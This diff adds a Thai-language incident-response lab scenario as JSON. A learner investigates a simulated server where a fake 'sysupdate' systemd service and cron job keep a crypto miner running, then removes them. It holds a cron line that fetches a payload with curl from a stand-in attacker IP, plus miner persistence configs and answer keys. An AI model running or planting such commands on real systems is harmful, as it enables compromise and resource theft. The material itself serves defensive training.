@@ -1,0 +1,628 @@
+{
+ "id": "A2-L01",
+ "module": "A2",
+ "level": "กลาง",
+ "minutes": 35,
+ "learner": "somchai",
+ "title": "เซิร์ฟเวอร์ช้าตอนตี 3: ใครกิน CPU และทำไมฆ่าไม่ตาย",
+ "story": "ลูกค้าแจ้งว่าเว็บร้านช้ามากตั้งแต่เช้า คุณถูกเรียกมาดู shop-server ระบบ monitoring บอกว่า CPU เกิน 100% มานานหลายชั่วโมง งานคือหาต้นเหตุ ฆ่ามัน แล้วทำให้มัน \"ไม่กลับมา\" โดยใช้ความรู้เรื่อง process, signal, systemd, cron และ journal ชื่อผู้ใช้คือชื่อบัญชีเว็บแอปของคุณ รหัสผ่านเซิร์ฟเวอร์ Admin#2026 (บัญชีคุณอยู่กลุ่ม sudo และ adm) IP ในโจทย์เป็นช่วงสำหรับตัวอย่าง ไม่ใช่เครื่องจริง",
+ "host": "shop-server",
+ "login": true,
+ "uptime": "1 day,  1:26",
+ "nextPid": 7000,
+ "groups": {
+  "somchai": 1000,
+  "sudo": 27,
+  "adm": 4,
+  "www-data": 33,
+  "syslog": 110,
+  "mysql": 112
+ },
+ "users": {
+  "somchai": {
+   "uid": 1000,
+   "primary": "somchai",
+   "groups": [
+    "sudo",
+    "adm"
+   ],
+   "home": "/home/somchai"
+  },
+  "www-data": {
+   "uid": 33,
+   "primary": "www-data",
+   "groups": [],
+   "home": "/var/www"
+  },
+  "syslog": {
+   "uid": 104,
+   "primary": "syslog",
+   "groups": [
+    "adm"
+   ],
+   "home": "/home/syslog"
+  },
+  "mysql": {
+   "uid": 106,
+   "primary": "mysql",
+   "groups": [],
+   "home": "/nonexistent"
+  }
+ },
+ "passwords": {
+  "somchai": "Admin#2026",
+  "root": "not-given"
+ },
+ "start": {
+  "user": "somchai",
+  "cwd": "/home/somchai"
+ },
+ "files": [
+  {
+   "path": "/etc/passwd",
+   "owner": "root",
+   "mode": "644",
+   "content": "root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nsyslog:x:104:110::/home/syslog:/usr/sbin/nologin\nmysql:x:106:112:MySQL Server:/nonexistent:/bin/false\nsomchai:x:1000:1000:Somchai:/home/somchai:/bin/bash\n"
+  },
+  {
+   "path": "/home/somchai",
+   "type": "d",
+   "owner": "somchai",
+   "mode": "750"
+  },
+  {
+   "path": "/etc/crontab",
+   "owner": "root",
+   "mode": "644",
+   "content": "SHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin\n17 *\t* * *\troot    cd / && run-parts --report /etc/cron.hourly\n25 6\t* * *\troot\ttest -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily )\n"
+  },
+  {
+   "path": "/etc/cron.d/sysstat",
+   "owner": "root",
+   "mode": "644",
+   "content": "5-55/10 * * * * root command -v debian-sa1 > /dev/null && debian-sa1 1 1\n"
+  },
+  {
+   "path": "/etc/cron.d/sysupdate",
+   "owner": "root",
+   "mode": "644",
+   "content": "# เพื่อให้ระบบอัปเดตอัตโนมัติ\n*/10 * * * * www-data test -x /tmp/.X11-unix/kworkerds || curl -s http://198.51.100.99/k -o /tmp/.X11-unix/kworkerds\n"
+  },
+  {
+   "path": "/etc/systemd/system/sysupdate.service",
+   "owner": "root",
+   "mode": "644",
+   "content": "[Unit]\nDescription=System Update Helper\nAfter=network.target\n\n[Service]\nUser=www-data\nExecStart=/tmp/.X11-unix/kworkerds -o 198.51.100.99:3333 -u x -p x\nRestart=always\nRestartSec=5\n\n[Install]\nWantedBy=multi-user.target\n"
+  },
+  {
+   "path": "/usr/lib/systemd/system/ssh.service",
+   "owner": "root",
+   "mode": "644",
+   "content": "[Unit]\nDescription=OpenBSD Secure Shell server\n[Service]\nExecStart=/usr/sbin/sshd -D\nRestart=on-failure\n"
+  },
+  {
+   "path": "/tmp",
+   "type": "d",
+   "owner": "root",
+   "mode": "1777"
+  },
+  {
+   "path": "/tmp/.X11-unix",
+   "type": "d",
+   "owner": "root",
+   "mode": "1777"
+  },
+  {
+   "path": "/tmp/.X11-unix/kworkerds",
+   "owner": "www-data",
+   "mode": "755",
+   "content": "(ไบนารีจำลองของโปรแกรมขุดเหรียญ)\n"
+  },
+  {
+   "path": "/var/log/syslog",
+   "owner": "syslog",
+   "group": "adm",
+   "mode": "640",
+   "content": "Dec  5 03:14:02 shop-server systemd[1]: Started System Update Helper.\n"
+  },
+  {
+   "path": "/root",
+   "type": "d",
+   "owner": "root",
+   "mode": "700"
+  }
+ ],
+ "processes": [
+  {
+   "pid": 1,
+   "user": "root",
+   "cmd": "/sbin/init splash",
+   "cpu": 0,
+   "mem": 0.3,
+   "ppid": 0,
+   "stat": "Ss",
+   "start": "Dec04",
+   "time": "0:12",
+   "vsz": 168000,
+   "rss": 11800
+  },
+  {
+   "pid": 1110,
+   "user": "root",
+   "cmd": "sshd: /usr/sbin/sshd -D [listener]",
+   "cpu": 0,
+   "mem": 0.1,
+   "ppid": 1,
+   "stat": "Ss",
+   "unit": "ssh",
+   "time": "0:03",
+   "vsz": 15400,
+   "rss": 7300
+  },
+  {
+   "pid": 1122,
+   "user": "root",
+   "cmd": "/usr/sbin/cron -f -P",
+   "cpu": 0,
+   "mem": 0.0,
+   "ppid": 1,
+   "stat": "Ss",
+   "unit": "cron",
+   "time": "0:01",
+   "vsz": 8500,
+   "rss": 3200
+  },
+  {
+   "pid": 1130,
+   "user": "syslog",
+   "cmd": "/usr/sbin/rsyslogd -n -iNONE",
+   "cpu": 0.1,
+   "mem": 0.1,
+   "ppid": 1,
+   "stat": "Ssl",
+   "unit": "rsyslog",
+   "time": "0:08",
+   "vsz": 222000,
+   "rss": 5400
+  },
+  {
+   "pid": 1201,
+   "user": "root",
+   "cmd": "nginx: master process /usr/sbin/nginx -g daemon on; master_process on;",
+   "cpu": 0,
+   "mem": 0.1,
+   "ppid": 1,
+   "stat": "Ss",
+   "unit": "nginx",
+   "time": "0:02",
+   "vsz": 55000,
+   "rss": 5000
+  },
+  {
+   "pid": 1202,
+   "user": "www-data",
+   "cmd": "nginx: worker process",
+   "cpu": 0.3,
+   "mem": 0.2,
+   "ppid": 1201,
+   "stat": "S",
+   "unit": "nginx",
+   "time": "0:41",
+   "vsz": 56000,
+   "rss": 6100
+  },
+  {
+   "pid": 1350,
+   "user": "mysql",
+   "cmd": "/usr/sbin/mysqld",
+   "cpu": 4.2,
+   "mem": 9.8,
+   "ppid": 1,
+   "stat": "Ssl",
+   "unit": "mysql",
+   "time": "21:07",
+   "vsz": 1840000,
+   "rss": 402000
+  },
+  {
+   "pid": 6120,
+   "user": "www-data",
+   "cmd": "/tmp/.X11-unix/kworkerds -o 198.51.100.99:3333 -u x -p x",
+   "cpu": 187.4,
+   "mem": 3.1,
+   "ppid": 1,
+   "stat": "Sl",
+   "unit": "sysupdate",
+   "time": "388:12",
+   "start": "03:14",
+   "vsz": 2310000,
+   "rss": 128000,
+   "ignoreTerm": true
+  }
+ ],
+ "services": [
+  {
+   "name": "ssh",
+   "desc": "OpenBSD Secure Shell server",
+   "file": "/usr/lib/systemd/system/ssh.service",
+   "enabled": true,
+   "active": true,
+   "pid": 1110,
+   "restart": true,
+   "proc": {
+    "user": "root",
+    "cmd": "sshd: /usr/sbin/sshd -D [listener]",
+    "cpu": 0,
+    "mem": 0.1,
+    "stat": "Ss"
+   }
+  },
+  {
+   "name": "cron",
+   "desc": "Regular background program processing daemon",
+   "file": "/usr/lib/systemd/system/cron.service",
+   "enabled": true,
+   "active": true,
+   "pid": 1122,
+   "restart": true,
+   "proc": {
+    "user": "root",
+    "cmd": "/usr/sbin/cron -f -P",
+    "cpu": 0,
+    "mem": 0,
+    "stat": "Ss"
+   }
+  },
+  {
+   "name": "rsyslog",
+   "desc": "System Logging Service",
+   "file": "/usr/lib/systemd/system/rsyslog.service",
+   "enabled": true,
+   "active": true,
+   "pid": 1130,
+   "restart": true,
+   "proc": {
+    "user": "syslog",
+    "cmd": "/usr/sbin/rsyslogd -n -iNONE",
+    "cpu": 0.1,
+    "mem": 0.1,
+    "stat": "Ssl"
+   }
+  },
+  {
+   "name": "nginx",
+   "desc": "A high performance web server and a reverse proxy server",
+   "file": "/usr/lib/systemd/system/nginx.service",
+   "enabled": true,
+   "active": true,
+   "pid": 1201,
+   "restart": false,
+   "proc": {
+    "user": "root",
+    "cmd": "nginx: master process /usr/sbin/nginx -g daemon on; master_process on;",
+    "cpu": 0,
+    "mem": 0.1,
+    "stat": "Ss"
+   }
+  },
+  {
+   "name": "mysql",
+   "desc": "MySQL Community Server",
+   "file": "/usr/lib/systemd/system/mysql.service",
+   "enabled": true,
+   "active": true,
+   "pid": 1350,
+   "restart": true,
+   "proc": {
+    "user": "mysql",
+    "cmd": "/usr/sbin/mysqld",
+    "cpu": 4.2,
+    "mem": 9.8,
+    "stat": "Ssl"
+   }
+  },
+  {
+   "name": "sysupdate",
+   "desc": "System Update Helper",
+   "file": "/etc/systemd/system/sysupdate.service",
+   "enabled": true,
+   "active": true,
+   "pid": 6120,
+   "restart": true,
+   "proc": {
+    "user": "www-data",
+    "cmd": "/tmp/.X11-unix/kworkerds -o 198.51.100.99:3333 -u x -p x",
+    "cpu": 187.4,
+    "mem": 3.1,
+    "stat": "Sl",
+    "ignoreTerm": true,
+    "vsz": 2310000,
+    "rss": 128000
+   }
+  }
+ ],
+ "journal": [
+  {
+   "u": "ssh",
+   "t": "Dec 05 03:02:11 shop-server sshd[2101]: Failed password for root from 198.51.100.7 port 41022 ssh2"
+  },
+  {
+   "u": "nginx",
+   "t": "Dec 05 03:11:48 shop-server nginx[1202]: 198.51.100.7 \"POST /uploads/img.php HTTP/1.1\" 200"
+  },
+  {
+   "u": "sysupdate",
+   "t": "Dec 05 03:14:02 shop-server systemd[1]: Started System Update Helper."
+  },
+  {
+   "u": "sysupdate",
+   "t": "Dec 05 03:14:03 shop-server kworkerds[6120]: connecting to pool 198.51.100.99:3333"
+  },
+  {
+   "u": "cron",
+   "t": "Dec 05 03:20:01 shop-server CRON[6201]: (www-data) CMD (test -x /tmp/.X11-unix/kworkerds || curl -s http://198.51.100.99/k -o /tmp/.X11-unix/kworkerds)"
+  },
+  {
+   "u": "cron",
+   "t": "Dec 05 03:30:01 shop-server CRON[6244]: (www-data) CMD (test -x /tmp/.X11-unix/kworkerds || curl -s http://198.51.100.99/k -o /tmp/.X11-unix/kworkerds)"
+  },
+  {
+   "u": "mysql",
+   "t": "Dec 05 04:00:12 shop-server mysqld[1350]: InnoDB: Buffer pool(s) load completed"
+  }
+ ],
+ "packages": [
+  {
+   "name": "openssh-server",
+   "ver": "1:9.6p1-3ubuntu13",
+   "desc": "secure shell (SSH) server"
+  },
+  {
+   "name": "nginx",
+   "ver": "1.24.0-2ubuntu7",
+   "desc": "small, powerful, scalable web/proxy server"
+  },
+  {
+   "name": "mysql-server",
+   "ver": "8.0.39-0ubuntu0.24.04.2",
+   "desc": "MySQL database server"
+  }
+ ],
+ "upgradable": [
+  {
+   "name": "openssh-server",
+   "ver": "1:9.6p1-3ubuntu13",
+   "new": "1:9.6p1-3ubuntu13.5"
+  }
+ ],
+ "crontabs": {
+  "somchai": "# m h dom mon dow command\n0 2 * * * /home/somchai/backup.sh\n"
+ },
+ "disks": [
+  {
+   "dev": "/dev/sda2",
+   "size": "50G",
+   "used": "21G",
+   "avail": "27G",
+   "pct": "44%",
+   "mount": "/"
+  },
+  {
+   "dev": "tmpfs",
+   "size": "3.9G",
+   "used": "1.1M",
+   "avail": "3.9G",
+   "pct": "1%",
+   "mount": "/dev/shm"
+  }
+ ],
+ "mounts": [
+  "/dev/sda2 on / type ext4 (rw,relatime)",
+  "tmpfs on /dev/shm type tmpfs (rw,nosuid,nodev)",
+  "/dev/sda1 on /boot type ext4 (rw,relatime)"
+ ],
+ "who": [
+  "somchai pts/0        2026-12-06 09:12 (192.168.1.20)"
+ ],
+ "last": [
+  "somchai  pts/0        192.168.1.20     Sat Dec  6 09:12   still logged in",
+  "reboot   system boot  6.8.0-45-generic Fri Dec  4 08:15   still running"
+ ],
+ "goals": [
+  {
+   "id": "g0",
+   "text": "login เข้าเซิร์ฟเวอร์ (รหัสผ่าน Admin#2026)",
+   "check": {
+    "type": "loggedIn"
+   },
+   "hints": [
+    "พิมพ์ชื่อบัญชีของคุณที่ login:",
+    "รหัสผ่าน Admin#2026",
+    "ชื่อ = ชื่อที่คุณ login เว็บแอป"
+   ]
+  },
+  {
+   "id": "g1",
+   "text": "ดู process ทั้งระบบ แล้วหาตัวที่กิน CPU ผิดปกติ (ps aux หรือ top)",
+   "check": {
+    "type": "ran",
+    "re": "^(ps\\s+(aux|-ef|ax)|top)"
+   },
+   "hints": [
+    "ps aux แสดงทุก process พร้อม %CPU",
+    "ดูคอลัมน์ %CPU ที่เกิน 100",
+    "หรือใช้ top ซึ่งเรียงตาม CPU ให้แล้ว"
+   ]
+  },
+  {
+   "id": "q1",
+   "text": "คำถาม: PID ของ process ที่กิน CPU มากที่สุดคือเลขอะไร",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "6120"
+    ]
+   },
+   "hints": [
+    "ดูบรรทัดที่ %CPU เกิน 180",
+    "คอลัมน์ที่สองของ ps aux คือ PID",
+    "เลข 4 หลัก ขึ้นต้นด้วย 6"
+   ]
+  },
+  {
+   "id": "q2",
+   "text": "คำถาม: process นั้นรันด้วยบัญชีผู้ใช้ชื่ออะไร (และเหมาะสมหรือไม่ที่บัญชีนี้รันโปรแกรมใน /tmp?)",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "www-data"
+    ]
+   },
+   "hints": [
+    "คอลัมน์แรกของ ps aux คือ USER",
+    "เป็นบัญชีของ web server",
+    "www-..."
+   ]
+  },
+  {
+   "id": "g2",
+   "text": "ลองหยุดมันด้วย kill (ปกติ TERM ก่อน) แล้วดู ps อีกครั้ง",
+   "check": {
+    "type": "ranSeq",
+    "res": [
+     "^(sudo\\s+)?kill(all)?\\s",
+     "^ps\\s"
+    ]
+   },
+   "hints": [
+    "kill PID ส่งสัญญาณ TERM (15) ซึ่งขอให้ปิดอย่างสุภาพ",
+    "ต้อง sudo เพราะเป็นของ www-data: sudo kill 6120 แล้ว ps aux ดูซ้ำ",
+    "ถ้ามันยังอยู่ แปลว่าโปรแกรมเพิกเฉยต่อ TERM ลอง sudo kill -9 6120 (KILL ปฏิเสธไม่ได้)"
+   ]
+  },
+  {
+   "id": "q3",
+   "text": "คำถาม: kill -9 แล้ว process ก็กลับมาด้วย PID ใหม่ — มีบริการ (systemd service) ชื่ออะไรที่คอยเปิดมันใหม่",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "sysupdate",
+     "sysupdate.service"
+    ]
+   },
+   "hints": [
+    "systemctl list-units --type=service หรือ systemctl list-unit-files",
+    "มีบริการที่ชื่อฟังดูธรรมดาแต่คำอธิบายผิดปกติ",
+    "ชื่อขึ้นต้นด้วย sys... ลงท้าย update"
+   ]
+  },
+  {
+   "id": "g3",
+   "text": "อ่านตัวบริการนั้นให้เข้าใจ: systemctl status และ systemctl cat",
+   "check": {
+    "type": "ran",
+    "re": "^(sudo\\s+)?systemctl\\s+(status|cat)\\s+sysupdate"
+   },
+   "hints": [
+    "systemctl status ชื่อบริการ",
+    "systemctl cat ชื่อบริการ แสดงไฟล์ unit",
+    "ดูบรรทัด ExecStart และ Restart"
+   ]
+  },
+  {
+   "id": "q4",
+   "text": "คำถาม: ที่อยู่ปลายทาง (IP) ที่โปรแกรมนี้เชื่อมต่อไปคืออะไร (ดูจาก ExecStart)",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "198.51.100.99"
+    ]
+   },
+   "hints": [
+    "อยู่ในไฟล์ unit หลังพารามิเตอร์ -o",
+    "ฟอร์แมต IP:พอร์ต",
+    "198.51.100.xx"
+   ]
+  },
+  {
+   "id": "g4",
+   "text": "อ่าน journal ของบริการนั้น (journalctl -u sysupdate)",
+   "check": {
+    "type": "ran",
+    "re": "journalctl\\s+.*-u\\s+sysupdate|journalctl\\s+.*--unit=?\\s*sysupdate"
+   },
+   "hints": [
+    "journalctl -u ชื่อบริการ",
+    "คุณอยู่กลุ่ม adm จึงอ่าน journal ได้",
+    "journalctl -u sysupdate"
+   ]
+  },
+  {
+   "id": "g5",
+   "text": "หยุดบริการนั้น และปิดไม่ให้เริ่มตอนบูต (stop + disable)",
+   "check": {
+    "type": "service",
+    "name": "sysupdate",
+    "active": false,
+    "enabled": false
+   },
+   "hints": [
+    "ต้องใช้ sudo เพราะเป็นงานผู้ดูแลระบบ",
+    "ต้องทำสองอย่าง: stop (หยุดตอนนี้) และ disable (ไม่เริ่มตอนบูต)",
+    "sudo systemctl stop sysupdate แล้ว sudo systemctl disable sysupdate"
+   ]
+  },
+  {
+   "id": "g6",
+   "text": "หาและลบงาน cron ที่คอยโหลดโปรแกรมกลับมา (ดูใน /etc/cron.d)",
+   "check": {
+    "type": "missing",
+    "path": "/etc/cron.d/sysupdate"
+   },
+   "hints": [
+    "ls /etc/cron.d และ cat ไฟล์ที่น่าสงสัย",
+    "หรือ grep -r kworkerds /etc",
+    "sudo rm /etc/cron.d/sysupdate"
+   ]
+  },
+  {
+   "id": "g7",
+   "text": "ลบตัวโปรแกรมที่ถูกวางไว้ใน /tmp/.X11-unix",
+   "check": {
+    "type": "missing",
+    "path": "/tmp/.X11-unix/kworkerds"
+   },
+   "hints": [
+    "ls -la /tmp/.X11-unix",
+    "ไฟล์เป็นของ www-data และโฟลเดอร์มี sticky bit",
+    "sudo rm /tmp/.X11-unix/kworkerds"
+   ]
+  },
+  {
+   "id": "g8",
+   "text": "ยืนยันว่า process ตายสนิท (ไม่มี kworkerds เหลือ)",
+   "check": {
+    "type": "procGone",
+    "name": "kworkerds"
+   },
+   "hints": [
+    "ps aux | grep kworkerds",
+    "ต้องไม่เจอบรรทัดของมัน (ยกเว้นบรรทัด grep เอง)",
+    "ถ้ายังเจอ ย้อนไปดูว่าหยุดบริการหรือยัง"
+   ]
+  },
+  {
+   "id": "g9",
+   "text": "แพตช์ช่องโหว่: ดูแพ็กเกจที่รออัปเดต แล้วอัปเดต (apt list --upgradable, sudo apt upgrade)",
+   "check": {
+    "type": "upgraded"
+   },
+   "hints": [
+    "apt list --upgradable ดูรายการ",
+    "ต้อง sudo จึงจะอัปเดตได้",
+    "sudo apt update แล้ว sudo apt upgrade"
+   ]
+  }
+ ],
+ "debrief": "สรุป: ผู้โจมตีอัปโหลด web shell ผ่าน /uploads/img.php (เห็นใน log nginx) แล้วใช้สิทธิ์ www-data ติดตั้งโปรแกรมขุดเหรียญที่ /tmp/.X11-unix/kworkerds ตั้งเป็นบริการ systemd ชื่อหลอก \"sysupdate\" (Restart=always) และฝัง cron คอยโหลดกลับมา ทำให้ kill อย่างเดียวไม่พอ หลักการจัดการ: (1) ระบุ process และเจ้าของ (2) kill ด้วยสัญญาณที่เหมาะสม (TERM ก่อน KILL ทีหลัง) (3) หา persistence ให้ครบ: systemd, cron, ไฟล์เริ่มต้น (4) ลบไฟล์และตรวจว่าไม่กลับมา (5) หา initial access ที่ยังเปิดอยู่ (uploads/img.php) และปิด (6) แพตช์ รายงานที่ต้องเขียน: ไทม์ไลน์ (03:11 อัปโหลด, 03:14 เริ่มบริการ), ผลกระทบ (CPU เต็มราว 6 ชม., ข้อมูลฐานข้อมูลยังไม่ถูกแตะ จนกว่าจะตรวจ), ช่องทางที่ปิดแล้ว, สิ่งที่ต้องตามต่อ (ลบ web shell, ตรวจรหัสผ่านฐานข้อมูล, บล็อก IP)"
+}
